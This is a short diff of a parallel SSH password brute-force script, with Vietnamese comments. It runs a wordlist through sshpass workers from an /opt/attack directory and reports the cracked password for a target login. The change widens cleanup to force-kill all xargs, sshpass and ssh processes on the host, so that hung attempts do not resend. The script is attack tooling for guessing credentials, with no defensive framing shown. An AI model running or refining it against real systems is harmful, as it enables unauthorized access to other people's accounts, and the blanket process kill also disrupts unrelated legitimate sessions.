@@ -28,7 +28,8 @@ fi
 rm -f "$FOUND"
 nl -ba -w1 -s' ' "$WORDLIST" | timeout "$LIMIT" xargs -P "$WORKERS" -L1 /opt/attack/bf-try.sh
 rc=${PIPESTATUS[1]}
-pkill -KILL -x sshpass 2>/dev/null || true
+# dọn sạch: xargs, sshpass và cả tiến trình ssh con (kết nối treo sẽ gửi lại khi được gỡ chặn)
+pkill -KILL -x xargs 2>/dev/null; pkill -KILL -x sshpass 2>/dev/null; pkill -KILL -x ssh 2>/dev/null || true
 if [ -e "$FOUND" ]; then
   echo "[+] KẾT QUẢ: mật khẩu của ${LOGIN} là '$(cat "$FOUND")'"
 elif [ "$rc" = 124 ]; then
